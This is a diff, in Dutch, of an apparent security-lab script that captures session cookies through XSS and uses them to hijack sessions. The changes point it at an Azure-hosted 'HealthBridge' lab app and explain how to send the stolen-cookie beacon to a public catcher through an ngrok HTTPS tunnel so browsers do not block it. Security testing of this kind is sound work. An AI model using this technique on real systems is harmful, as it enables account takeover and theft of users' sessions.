@@ -15,10 +15,16 @@ Stappen:
 
 Alleen voor de eigen, geautoriseerde HealthBridge-labomgeving.
 
-Gebruik:
-  python live_capture.py --url http://localhost:8080
-  python live_capture.py --url http://localhost:8080 --catcher-host 192.168.1.50
-  python live_capture.py --url http://localhost:8080 --no-plant   # payload staat al
+Gebruik (standaard-URL = de Azure-lab-app):
+  python live_capture.py
+  python live_capture.py --catcher-host <publieke-host> --catcher-port 9000
+  python live_capture.py --url http://localhost:8080          # lokaal testen
+
+Opmerking (Azure/HTTPS): de Azure-app draait over HTTPS. Een cookie-beacon naar een
+HTTP-catcher wordt door de browser geblokkeerd (mixed content). Zet de catcher daarom
+achter een publiek HTTPS-endpoint (bv. een ngrok-tunnel) en geef die via --catcher-host.
+Lokaal over HTTP speelt dit niet. De geautomatiseerde variant (mitm_demo.py) emuleert het
+slachtoffer server-side en heeft hier geen last van.
 """
 import argparse
 import threading
@@ -143,7 +149,7 @@ def hijack(base: str, cookie_value: str) -> tuple[bool, str]:
 
 def main():
     ap = argparse.ArgumentParser(description="Live XSS session capture")
-    ap.add_argument("--url", default="http://localhost:8080")
+    ap.add_argument("--url", default="https://healthbridge-lab-app.azurewebsites.net")
     ap.add_argument("--catcher-host", default="localhost",
                     help="host die het SLACHTOFFER kan bereiken (payload-doel)")
     ap.add_argument("--catcher-port", type=int, default=9000)
